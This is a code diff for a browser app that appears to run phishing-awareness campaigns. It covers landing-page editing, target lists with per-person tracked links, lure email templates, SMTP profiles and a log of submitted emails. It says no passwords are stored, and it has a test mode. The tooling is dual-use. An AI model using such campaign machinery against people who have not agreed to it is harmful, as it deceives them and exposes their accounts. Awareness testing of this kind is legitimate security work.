     DB.pages=DB.pages.filter(function(p){return p.id!==b.dataset.del});save();render();
   }});
 }
-
 function bindCommon(){
-  document.querySelectorAll('[data-copy]').forEach(function(b){b.onclick=function(){
+  $$('[data-copy]').forEach(function(b){b.onclick=function(){
     var v=b.dataset.copy;
-    if(navigator.clipboard&&navigator.clipboard.writeText){navigator.clipboard.writeText(v).then(function(){toast('Link copied')}).catch(function(){prompt('Copy this link',v)})}
+    if(navigator.clipboard&&navigator.clipboard.writeText)navigator.clipboard.writeText(v).then(function(){toast('Link copied')}).catch(function(){prompt('Copy this link',v)});
     else prompt('Copy this link',v);
   }});
-  document.querySelectorAll('[data-edit]').forEach(function(b){b.onclick=function(){go('/edit/'+b.dataset.edit)}});
+  $$('[data-edit]').forEach(function(b){b.onclick=function(){go('/edit/'+b.dataset.edit)}});
 }
 
 /* ---------- editor ---------- */
 function renderEditor(id){
   var p=getPage(id);if(!p){go('/pages');return}
   var opts=DB.pages.filter(function(x){return x.id!==p.id}).map(function(x){return '<option value="'+x.id+'" '+(p.nextPageId===x.id?'selected':'')+'>'+esc(x.name)+'</option>'}).join('');
-  var body='<h2>'+esc(p.name)+'</h2><p class="sub mono">'+esc(pageLink(p.slug))+'</p>'+
-  '<div class="card"><div class="row"><button class="sm" data-copy="'+esc(pageLink(p.slug))+'">Copy link</button><a href="'+pageLink(p.slug)+'" target="_blank" rel="noopener"><button class="sm">Open</button></a><button class="sm" id="save">Save changes</button></div></div>'+
-  '<div class="card"><label>Page name</label><input id="nm" value="'+esc(p.name)+'">'+
-  '<label>After they submit</label><select id="os"><option value="success"'+(p.onSubmit==='success'?' selected':'')+'>Show a success screen</option><option value="next"'+(p.onSubmit==='next'?' selected':'')+'>Go to another page</option><option value="close"'+(p.onSubmit==='close'?' selected':'')+'>Close with a message</option></select>'+
-  '<label>Next page</label><select id="np"><option value="">(none)</option>'+opts+'</select>'+
-  '<label>Success screen</label><select id="sv"><option value="thanks"'+(p.successVariant==='thanks'?' selected':'')+'>Thank you</option><option value="verify"'+(p.successVariant==='verify'?' selected':'')+'>Verification complete</option><option value="security"'+(p.successVariant==='security'?' selected':'')+'>Security test notice</option></select></div>'+
-  '<div class="card"><label>HTML</label><textarea id="html" style="min-height:260px">'+esc(p.html)+'</textarea><label>Live preview</label><iframe id="pv" style="width:100%;height:420px;border:1px solid var(--line);border-radius:12px;background:#fff"></iframe></div>';
+  var body='<div class="kicker">Editor</div><h2>'+esc(p.name)+'</h2><p class="lede mono">'+esc(pageLink(p.slug))+'</p>'+
+  '<div class="row" style="margin-bottom:20px"><button class="btn sm" data-copy="'+esc(pageLink(p.slug))+'">Copy link</button><a class="btn sm" href="'+pageLink(p.slug)+'" target="_blank" rel="noopener">Open</a><button class="btn pri sm" id="save">Save changes</button></div>'+
+  '<div class="card" style="margin-bottom:18px"><div class="grid" style="grid-template-columns:1fr 1fr 1fr">'+
+    '<div><label>Page name</label><input id="nm" value="'+esc(p.name)+'"></div>'+
+    '<div><label>After they submit</label><select id="os"><option value="success"'+(p.onSubmit==='success'?' selected':'')+'>Success screen</option><option value="next"'+(p.onSubmit==='next'?' selected':'')+'>Go to next page</option><option value="close"'+(p.onSubmit==='close'?' selected':'')+'>Close with a message</option></select></div>'+
+    '<div><label>Success screen</label><select id="sv"><option value="thanks"'+(p.successVariant==='thanks'?' selected':'')+'>Thank you</option><option value="verify"'+(p.successVariant==='verify'?' selected':'')+'>Verification complete</option><option value="security"'+(p.successVariant==='security'?' selected':'')+'>Security test notice</option></select></div>'+
+  '</div><label>Next page</label><select id="np"><option value="">(none)</option>'+opts+'</select></div>'+
+  '<div class="editor-grid"><div class="card" style="padding:0;overflow:hidden"><div class="btabs" style="border-bottom:1px solid var(--line);padding:10px 14px"><span class="kicker">HTML</span></div><textarea id="html" style="border:0;border-radius:0;min-height:420px;background:#FCFAF7">'+esc(p.html)+'</textarea></div>'+
+  '<div class="card" style="padding:0;overflow:hidden"><div class="btabs" style="border-bottom:1px solid var(--line);padding:10px 14px"><span class="kicker">Live preview</span></div><iframe id="pv" style="width:100%;height:420px;border:0;background:#fff;display:block"></iframe></div></div>';
   shell('/pages',body);
   bindCommon();
   var pv=$('#pv');pv.srcdoc=pageDoc(p);
@@ -275,51 +318,58 @@ function renderEditor(id){
 /* ---------- campaigns ---------- */
 function renderCampaigns(){
   var pageOpts=DB.pages.map(function(p){return '<option value="'+p.id+'">'+esc(p.name)+'</option>'}).join('');
-  var body='<h2>Campaigns</h2><p class="sub">A campaign ties targets to a page and gives each target its own tracked link.</p>'+
-  '<div class="card"><label>Campaign name</label><input id="cn" placeholder="Q1 awareness test">'+
-  '<label>Landing page</label><select id="cp">'+(pageOpts||'<option value="">Create a page first</option>')+'</select>'+
-  '<label>Mode</label><select id="cm"><option value="test">Test (kept out of live numbers)</option><option value="live">Live</option></select>'+
-  '<label>Expires</label><input id="ce" type="date">'+
-  '<div style="margin-top:16px"><button class="pri" id="addc">Create campaign</button></div></div>'+
-  '<div class="grid">'+(DB.campaigns.map(function(c){
+  var body='<div class="kicker">Outreach</div><h2>Campaigns</h2><p class="lede">A campaign ties your targets to one page and gives every target its own tracked link.</p>'+
+  '<div class="card" style="margin-bottom:24px"><h3 class="serif" style="font-size:20px;margin:0 0 4px">New campaign</h3>'+
+  '<div class="grid" style="grid-template-columns:1fr 1fr;margin-top:12px">'+
+   '<div><label>Campaign name</label><input id="cn" placeholder="Q1 awareness test"></div>'+
+   '<div><label>Landing page</label><select id="cp">'+(pageOpts||'<option value="">Create a page first</option>')+'</select></div>'+
+   '<div><label>Mode</label><select id="cm"><option value="test">Test (kept out of live numbers)</option><option value="live">Live</option></select></div>'+
+   '<div><label>Expires</label><input id="ce" type="date"></div>'+
+  '</div><button class="btn pri" id="addc" style="margin-top:18px">Create campaign</button></div>'+
+  (DB.campaigns.length?('<div class="card" style="padding:0;overflow:hidden"><table class="tbl"><tr><th>Campaign</th><th>Page</th><th>Mode</th><th>Targets</th><th>Expires</th><th></th></tr>'+
+  DB.campaigns.map(function(c){
     var pg=getPage(c.pageId);var n=DB.targets.filter(function(t){return t.campaignId===c.id}).length;
-    return '<div class="card"><div class="row" style="justify-content:space-between"><strong>'+esc(c.name)+'</strong><span class="pill '+(c.mode==='live'?'live':'test')+'">'+c.mode+'</span></div>'+
-    '<div class="sub" style="margin:6px 0">'+esc(pg?pg.name:'no page')+' · '+n+' targets'+(c.expiresAt?' · expires '+esc(c.expiresAt):'')+'</div>'+
-    '<div class="row"><button class="sm" data-targets="'+c.id+'">Targets & links</button><button class="sm danger" data-delc="'+c.id+'">Delete</button></div></div>';
-  }).join('')||'<div class="empty">No campaigns yet.</div>')+'</div>';
+    return '<tr><td><strong style="font-weight:500">'+esc(c.name)+'</strong></td><td>'+esc(pg?pg.name:'—')+'</td>'+
+    '<td><span class="pill '+(c.mode==='live'?'live':'test')+'">'+c.mode+'</span></td><td>'+n+'</td><td class="muted small">'+esc(c.expiresAt||'—')+'</td>'+
+    '<td style="text-align:right"><button class="btn sm" data-targets="'+c.id+'">Targets</button> <button class="btn sm danger" data-delc="'+c.id+'">Delete</button></td></tr>';
+  }).join('')+'</table></div>'):'<div class="empty">No campaigns yet. Create one above.</div>');
   shell('/campaigns',body);
   $('#addc').onclick=function(){
-    var n=$('#cn').value.trim();if(!n)return toast('Name it');
+    var n=$('#cn').value.trim();if(!n)return toast('Name the campaign');
+    if(!$('#cp').value)return toast('Create a page first');
     DB.campaigns.push({id:uid('cm'),name:n,pageId:$('#cp').value,mode:$('#cm').value,expiresAt:$('#ce').value,created:nowIso()});
     save();render();toast('Campaign created');
   };
-  document.querySelectorAll('[data-delc]').forEach(function(b){b.onclick=function(){
-    if(!confirm('Delete campaign and its targets?'))return;
+  $$('[data-delc]').forEach(function(b){b.onclick=function(){
+    if(!confirm('Delete this campaign and its targets?'))return;
     DB.campaigns=DB.campaigns.filter(function(c){return c.id!==b.dataset.delc});
     DB.targets=DB.targets.filter(function(t){return t.campaignId!==b.dataset.delc});save();render();
   }});
-  document.querySelectorAll('[data-targets]').forEach(function(b){b.onclick=function(){go('/targets/'+b.dataset.targets)}});
+  $$('[data-targets]').forEach(function(b){b.onclick=function(){go('/targets/'+b.dataset.targets)}});
 }
 
 /* ---------- targets ---------- */
-function renderTargets(campaignId){
-  var cid=campaignId||(DB.campaigns[0]&&DB.campaigns[0].id);
+function renderTargets(cid){
+  cid=cid||(DB.campaigns[0]&&DB.campaigns[0].id);
   var c=getCampaign(cid);
-  var body='<h2>Targets</h2><p class="sub">Paste emails, one per line. Each gets a unique tracked link.</p>';
-  if(!c){shell('/targets',body+'<div class="empty">Create a campaign first.</div>');return}
+  var head='<div class="kicker">Audience</div><h2>Targets</h2><p class="lede">Paste emails, one per line. Each target gets a unique tracked link that records clicks and submissions.</p>';
+  if(!c){shell('/targets',head+'<div class="empty">Create a campaign first.</div>');return}
   var list=DB.targets.filter(function(t){return t.campaignId===c.id});
-  body+='<div class="card"><strong>'+esc(c.name)+'</strong><label>Add targets (one email per line)</label><textarea id="em" placeholder="ada@company.com&#10;bola@company.com"></textarea><div style="margin-top:14px"><button class="pri" id="addt">Add targets</button></div></div>';
-  body+='<div class="card"><div class="row" style="justify-content:space-between"><strong>'+list.length+' targets</strong><button class="sm" id="copyall">Copy all links</button></div>'+
-  '<div style="overflow:auto"><table class="tbl"><tr><th>Email</th><th>Link</th><th></th></tr>'+
-  (list.map(function(t){return '<tr><td>'+esc(t.email)+'</td><td class="mono">'+esc(targetLink(t))+'</td><td><button class="sm" data-copy="'+esc(targetLink(t))+'">Copy</button></td></tr>'}).join('')||'<tr><td colspan="3" class="sub">None yet</td></tr>')+
+  var opts=DB.campaigns.map(function(x){return '<option value="'+x.id+'" '+(x.id===c.id?'selected':'')+'>'+esc(x.name)+'</option>'}).join('');
+  var body=head+'<div class="card" style="margin-bottom:20px"><div class="row" style="justify-content:space-between"><div><div class="kicker">Campaign</div><h3 class="serif" style="font-size:20px;margin:4px 0 0">'+esc(c.name)+'</h3></div><select id="sw" style="max-width:260px">'+opts+'</select></div>'+
+  '<label>Add targets (one email per line)</label><textarea id="em" placeholder="ada@company.com&#10;bola@company.com"></textarea><button class="btn pri" id="addt" style="margin-top:16px">Add targets</button></div>'+
+  '<div class="card" style="padding:0;overflow:hidden"><div class="row" style="justify-content:space-between;padding:16px 18px;border-bottom:1px solid var(--line)"><strong style="font-weight:500">'+list.length+' targets</strong><button class="btn sm" id="copyall">Copy all links</button></div>'+
+  '<div style="overflow:auto"><table class="tbl"><tr><th>Email</th><th>Tracked link</th><th></th></tr>'+
+  (list.map(function(t){return '<tr><td>'+esc(t.email)+'</td><td class="mono">'+esc(targetLink(t))+'</td><td style="text-align:right"><button class="btn sm" data-copy="'+esc(targetLink(t))+'">Copy</button></td></tr>'}).join('')||'<tr><td colspan="3" class="muted small" style="padding:20px">No targets yet.</td></tr>')+
   '</table></div></div>';
   shell('/targets',body);
   bindCommon();
+  $('#sw').onchange=function(){go('/targets/'+$('#sw').value)};
   $('#addt').onclick=function(){
     var lines=$('#em').value.split(/[\n,;]+/).map(function(s){return s.trim()}).filter(function(s){return s&&s.indexOf('@')>0});
     if(!lines.length)return toast('No valid emails');
     lines.forEach(function(e){DB.targets.push({id:uid('tg'),campaignId:c.id,email:e,token:uid('tk'),created:nowIso()})});
-    save();render();toast('Added '+lines.length);
+    save();render();toast('Added '+lines.length+' target'+(lines.length>1?'s':''));
   };
   $('#copyall').onclick=function(){
     var txt=list.map(function(t){return t.email+' '+targetLink(t)}).join('\n');
@@ -328,11 +378,11 @@ function renderTargets(campaignId){
   };
 }
 
-/* ---------- templates / sending ---------- */
+/* ---------- templates + sending ---------- */
 function renderTemplates(){
-  var body='<h2>Email templates</h2><p class="sub">Save the message that carries your link. Sending itself happens from your own mail tool.</p>'+
-  '<div class="card"><label>Name</label><input id="tn" placeholder="Password reset notice"><label>Subject</label><input id="ts"><label>Body</label><textarea id="tb" placeholder="Hi {{name}}, please review the attached notice."></textarea><div style="margin-top:14px"><button class="pri" id="savet">Save template</button></div></div>'+
-  '<div class="grid">'+(DB.templates.map(function(t){return '<div class="card"><strong>'+esc(t.name)+'</strong><div class="sub" style="margin:6px 0">'+esc(t.subject||'')+'</div><div class="mono" style="max-height:80px;overflow:hidden">'+esc(t.body||'')+'</div></div>'}).join('')||'<div class="empty">No templates yet.</div>')+'</div>';
+  var body='<div class="kicker">Messages</div><h2>Templates</h2><p class="lede">Save the message that carries your link. Sending happens from your own mail tool.</p>'+
+  '<div class="card" style="margin-bottom:22px"><label>Name</label><input id="tn" placeholder="Password reset notice"><label>Subject</label><input id="ts"><label>Body</label><textarea id="tb" placeholder="Hi {{name}}, please review the notice at {{link}}"></textarea><button class="btn pri" id="savet" style="margin-top:16px">Save template</button></div>'+
+  (DB.templates.length?('<div class="grid">'+DB.templates.map(function(t){return '<div class="card"><h3 class="serif" style="font-size:18px;margin:0 0 4px">'+esc(t.name)+'</h3><div class="muted small">'+esc(t.subject||'')+'</div><div class="mono" style="margin-top:10px;max-height:90px;overflow:hidden">'+esc(t.body||'')+'</div></div>'}).join('')+'</div>'):'<div class="empty">No templates yet.</div>');
   shell('/templates',body);
   $('#savet').onclick=function(){
     var n=$('#tn').value.trim();if(!n)return toast('Name it');
@@ -340,9 +390,15 @@ function renderTemplates(){
   };
 }
 function renderSending(){
-  var body='<h2>Sending profiles</h2><p class="sub">Keep your SMTP details here for reference. A static page cannot send mail itself, so you send from your own tool and paste the tracked link.</p>'+
-  '<div class="card"><label>Name</label><input id="pn" placeholder="Main SMTP"><label>From address</label><input id="pf" placeholder="security@yourdomain.com"><label>Host</label><input id="ph" placeholder="smtp.yourdomain.com"><label>Port</label><input id="pp" type="number" placeholder="587"><label>Username</label><input id="pu"><div style="margin-top:14px"><button class="pri" id="savep">Save profile</button></div><p class="sub" style="margin-top:10px">Never enter your password here. This build stores nothing secret.</p></div>'+
-  '<div class="grid">'+(DB.profiles.map(function(p){return '<div class="card"><strong>'+esc(p.name)+'</strong><div class="sub" style="margin:6px 0">'+esc(p.from)+'</div><div class="mono">'+esc(p.host)+':'+esc(p.port)+'</div></div>'}).join('')||'<div class="empty">No profiles yet.</div>')+'</div>';
+  var body='<div class="kicker">Delivery</div><h2>Sending profiles</h2><p class="lede">Keep your SMTP details here for reference. A static page cannot send mail itself, so you send from your own tool and paste the tracked link.</p>'+
+  '<div class="card" style="margin-bottom:22px"><div class="grid" style="grid-template-columns:1fr 1fr">'+
+  '<div><label>Name</label><input id="pn" placeholder="Main SMTP"></div>'+
+  '<div><label>From address</label><input id="pf" placeholder="security@yourdomain.com"></div>'+
+  '<div><label>Host</label><input id="ph" placeholder="smtp.yourdomain.com"></div>'+
+  '<div><label>Port</label><input id="pp" type="number" placeholder="587"></div>'+
+  '<div><label>Username</label><input id="pu" placeholder="apikey"></div></div>'+
+  '<button class="btn pri" id="savep" style="margin-top:16px">Save profile</button><p class="muted small" style="margin-top:12px">Never enter your password here. This build stores nothing secret.</p></div>'+
+  (DB.profiles.length?('<div class="grid">'+DB.profiles.map(function(p){return '<div class="card"><h3 class="serif" style="font-size:18px;margin:0 0 4px">'+esc(p.name)+'</h3><div class="muted small">'+esc(p.from)+'</div><div class="mono" style="margin-top:8px">'+esc(p.host)+':'+esc(p.port)+'</div></div>'}).join('')+'</div>'):'<div class="empty">No profiles yet.</div>');
   shell('/sending',body);
   $('#savep').onclick=function(){
     var n=$('#pn').value.trim();if(!n)return toast('Name it');
@@ -353,18 +409,18 @@ function renderSending(){
 /* ---------- submissions ---------- */
 function renderSubmissions(){
   var filter=window.__wmFilter||'live';
-  var all=eventsAll().filter(function(e){return e.type==='submit'});
+  var all=subs();
   var list=all.filter(function(e){return filter==='all'?true:(filter==='live'?e.mode==='live':e.mode!=='live')});
-  var body='<h2>Submissions</h2><p class="sub">Only the email and the timestamp are stored, never passwords.</p>'+
-  '<div class="tabs"><button class="'+(filter==='live'?'on':'')+'" data-f="live">Live ('+all.filter(function(e){return e.mode==='live'}).length+')</button>'+
-  '<button class="'+(filter==='test'?'on':'')+'" data-f="test">Test ('+all.filter(function(e){return e.mode!=='live'}).length+')</button>'+
-  '<button class="'+(filter==='all'?'on':'')+'" data-f="all">All ('+all.length+')</button>'+
-  '<button class="sm" id="csv">Export CSV</button></div>'+
-  '<div class="card" style="overflow:auto"><table class="tbl"><tr><th>Email</th><th>Page</th><th>Mode</th><th>When</th></tr>'+
-  (list.map(function(e){return '<tr><td>'+esc(e.email||'(none)')+'</td><td class="mono">'+esc(e.pageSlug||'')+'</td><td><span class="pill '+(e.mode==='live'?'live':'test')+'">'+(e.mode==='live'?'live':'test')+'</span></td><td class="mono">'+esc((e.occurredAt||'').replace('T',' ').slice(0,16))+'</td></tr>'}).join('')||'<tr><td colspan="4" class="sub">Nothing here yet.</td></tr>')+
-  '</table></div>';
+  var body='<div class="kicker">Results</div><h2>Submissions</h2><p class="lede">Only the email and the timestamp are stored, never passwords.</p>'+
+  '<div class="tabs"><button class="btn '+(filter==='live'?'on':'')+'" data-f="live">Live · '+all.filter(function(e){return e.mode==='live'}).length+'</button>'+
+  '<button class="btn '+(filter==='test'?'on':'')+'" data-f="test">Test · '+all.filter(function(e){return e.mode!=='live'}).length+'</button>'+
+  '<button class="btn '+(filter==='all'?'on':'')+'" data-f="all">All · '+all.length+'</button>'+
+  '<button class="btn" id="csv" style="margin-left:auto">Export CSV</button></div>'+
+  '<div class="card" style="padding:0;overflow:hidden"><div style="overflow:auto"><table class="tbl"><tr><th>Email</th><th>Page</th><th>Mode</th><th>When</th></tr>'+
+  (list.map(function(e){return '<tr><td>'+esc(e.email||'(none)')+'</td><td class="mono">'+esc(e.pageSlug||'')+'</td><td><span class="pill '+(e.mode==='live'?'live':'test')+'">'+(e.mode==='live'?'live':'test')+'</span></td><td class="muted small">'+esc((e.occurredAt||'').replace('T',' ').slice(0,16))+'</td></tr>'}).join('')||'<tr><td colspan="4" class="muted small" style="padding:24px">Nothing here yet.</td></tr>')+
+  '</table></div></div>';
   shell('/submissions',body);
-  document.querySelectorAll('[data-f]').forEach(function(b){b.onclick=function(){window.__wmFilter=b.dataset.f;render()}});
+  $$('[data-f]').forEach(function(b){b.onclick=function(){window.__wmFilter=b.dataset.f;render()}});
   $('#csv').onclick=function(){
     var rows=[['email','page','mode','when']].concat(list.map(function(e){return [e.email||'',e.pageSlug||'',e.mode||'',e.occurredAt||'']}));
     var csv=rows.map(function(r){return r.map(function(c){return '"'+String(c).replace(/"/g,'""')+'"'}).join(',')}).join('\n');
@@ -375,41 +431,43 @@ function renderSubmissions(){
 /* ---------- settings ---------- */
 function renderSettings(){
   var s=DB.settings||{};
-  var body='<h2>Settings</h2><p class="sub">Optional: connect Supabase so submissions from other devices and visitors are stored for real. Without it, events stay in this browser only.</p>'+
-  '<div class="card"><label>Supabase project URL</label><input id="su" value="'+esc(s.supabaseUrl||'')+'" placeholder="https://xxxx.supabase.co">'+
+  var body='<div class="kicker">Studio</div><h2>Settings</h2><p class="lede">Optional: connect Supabase so submissions from other devices are stored for real. Without it, events stay in this browser.</p>'+
+  '<div class="card" style="margin-bottom:20px"><label>Supabase project URL</label><input id="su" value="'+esc(s.supabaseUrl||'')+'" placeholder="https://xxxx.supabase.co">'+
   '<label>Supabase anon key</label><input id="sk" value="'+esc(s.supabaseKey||'')+'" placeholder="eyJhbGci...">'+
-  '<div style="margin-top:14px"><button class="pri" id="ss">Save</button></div>'+
-  '<p class="sub" style="margin-top:12px">Create a table named <span class="mono">submissions</span> with columns: page_slug, page_id, mode, type, email, campaign_id, target_token, user_agent. Enable insert for anon, no select.</p></div>'+
-  '<div class="card"><strong>Danger zone</strong><div class="row" style="margin-top:10px"><button class="sm danger" id="wipe">Erase all local data</button></div></div>';
+  '<button class="btn pri" id="ss" style="margin-top:18px">Save</button>'+
+  '<p class="muted small" style="margin-top:14px">Create a table named <span class="mono">submissions</span> with columns: page_slug, page_id, mode, type, email, campaign_id, target_token, user_agent. Allow insert for anon, no select.</p></div>'+
+  '<div class="card"><h3 class="serif" style="font-size:18px;margin:0 0 10px">Danger zone</h3><button class="btn danger sm" id="wipe">Erase all local data</button></div>';
   shell('/settings',body);
   $('#ss').onclick=function(){DB.settings={supabaseUrl:$('#su').value.trim(),supabaseKey:$('#sk').value.trim()};save();toast('Saved')};
   $('#wipe').onclick=function(){if(confirm('Erase everything on this device?')){localStorage.removeItem(K);location.reload()}};
 }
 
-/* ---------- public views ---------- */
+/* ---------- public ---------- */
 function publicShell(inner,ribbon){
-  app.innerHTML='<div style="min-height:100vh">'+(ribbon?'<div style="background:#f0a500;color:#2b1d00;font:600 12px system-ui;padding:6px 12px;text-align:center;letter-spacing:.6px">TEST MODE · this submission will not appear in live numbers</div>':'')+inner+'</div>';
+  app.innerHTML=(ribbon?'<div style="background:#B4740A;color:#fff;font:600 11px Inter,system-ui;letter-spacing:.14em;text-transform:uppercase;padding:8px;text-align:center">Test mode · not counted as live</div>':'')+inner;
 }
 function renderPublicPage(slug,token){
   var p=pageBySlug(slug);
-  if(!p){publicShell('<div class="center"><h2>Page not found</h2><p class="sub">This link does not match a page.</p><a href="'+baseUrl()+'">Home</a></div>');return}
-  publicShell('<iframe id="pf" style="width:100%;height:100vh;border:0;display:block" sandbox="allow-scripts allow-forms allow-popups"></iframe>',p.mode!=='live');
-  var f=$('#pf');f.srcdoc=pageDoc(p);
+  if(!p){publicShell('<div class="center" style="text-align:center"><h2 class="serif" style="font-size:28px">Page not found</h2><p class="muted">This link does not match a page.</p><a class="btn" href="'+baseUrl()+'">Home</a></div>');return}
+  publicShell('<iframe id="pf" style="width:100%;height:calc(100vh - '+(p.mode==='live'?'0px':'34px')+');border:0;display:block" sandbox="allow-scripts allow-forms allow-popups"></iframe>',p.mode!=='live');
+  $('#pf').srcdoc=pageDoc(p);
   window.__wmOnSubmit=function(email){handleSubmit(p,email,token)};
-  window.__wmCurrentPage=p;
 }
 function renderTrackedClick(token){
   var t=targetByToken(token);
-  if(!t){publicShell('<div class="center"><h2>Link expired</h2><p class="sub">This tracked link is not recognised.</p></div>');return}
+  if(!t){publicShell('<div class="center" style="text-align:center"><h2 class="serif">Link expired</h2><p class="muted">This tracked link is not recognised.</p></div>');return}
   var c=getCampaign(t.campaignId);var p=c?getPage(c.pageId):null;
-  if(!p){publicShell('<div class="center"><h2>No page attached</h2><p class="sub">The campaign behind this link has no landing page.</p></div>');return}
+  if(!p){publicShell('<div class="center" style="text-align:center"><h2 class="serif">No page attached</h2><p class="muted">This campaign has no landing page.</p></div>');return}
   recordEvent({type:'click',pageSlug:p.slug,pageId:p.id,mode:c.mode,campaignId:c.id,targetToken:token,email:t.email});
   renderPublicPage(p.slug,token);
 }
+function successBlock(t,b){
+  return '<div class="center" style="text-align:center"><div class="card"><div style="font-size:34px;color:#2E7D57">✓</div><h2 class="serif" style="font-size:26px;margin:8px 0 6px">'+esc(t)+'</h2><p class="muted small" style="margin:0">'+esc(b)+'</p></div></div>';
+}
 function renderSubmitLanding(token){
   var t=targetByToken(token);var c=t?getCampaign(t.campaignId):null;var p=c?getPage(c.pageId):null;
-  var variant=(p&&p.successVariant)||'thanks';var s=SUCCESS[variant]||SUCCESS.thanks;
-  publicShell('<div class="center"><div class="card" style="text-align:center"><div style="font-size:38px;margin-bottom:8px">✓</div><h2 style="margin-bottom:8px">'+esc(s.t)+'</h2><p class="sub" style="margin:0">'+esc(s.b)+'</p></div></div>');
+  var s=SUCCESS[(p&&p.successVariant)||'thanks']||SUCCESS.thanks;
+  publicShell(successBlock(s.t,s.b));
 }
 function handleSubmit(p,email,token){
   var c=null;if(token){var t=targetByToken(token);if(t)c=getCampaign(t.campaignId)}
@@ -417,15 +475,9 @@ function handleSubmit(p,email,token){
   recordEvent({type:'submit',pageSlug:p.slug,pageId:p.id,mode:mode,campaignId:c?c.id:null,targetToken:token||null,email:email});
   var next=(p.onSubmit==='next'&&p.nextPageId)?getPage(p.nextPageId):null;
   if(next){renderPublicPage(next.slug,token);return}
-  if(p.onSubmit==='close'){
-    publicShell('<div class="center"><div class="card" style="text-align:center"><h2 style="margin-bottom:8px">'+esc((SUCCESS[p.successVariant]||SUCCESS.thanks).t)+'</h2><p class="sub" style="margin:0">'+esc((SUCCESS[p.successVariant]||SUCCESS.thanks).b)+'</p></div></div>');
-    return;
-  }
-  if(token){renderSubmitLanding(token);return}
   var s=SUCCESS[p.successVariant]||SUCCESS.thanks;
-  publicShell('<div class="center"><div class="card" style="text-align:center"><div style="font-size:38px;margin-bottom:8px">✓</div><h2 style="margin-bottom:8px">'+esc(s.t)+'</h2><p class="sub" style="margin:0">'+esc(s.b)+'</p></div></div>');
+  publicShell(successBlock(s.t,s.b));
 }
-
 window.addEventListener('message',function(ev){
   if(!ev.data||!ev.data.wm)return;
   if(window.__wmOnSubmit)window.__wmOnSubmit(ev.data.email||'');
@@ -434,6 +486,6 @@ window.addEventListener('message',function(ev){
 /* ---------- boot ---------- */
 window.addEventListener('hashchange',render);
 load();
-if(route()==='/logout'){DB.session=false;sessionStorage.removeItem('wm_session');go('/dashboard')}
+if(route()==='/logout'){DB.session=false;sessionStorage.removeItem('wm_session');go('/');}
 render();
 })();
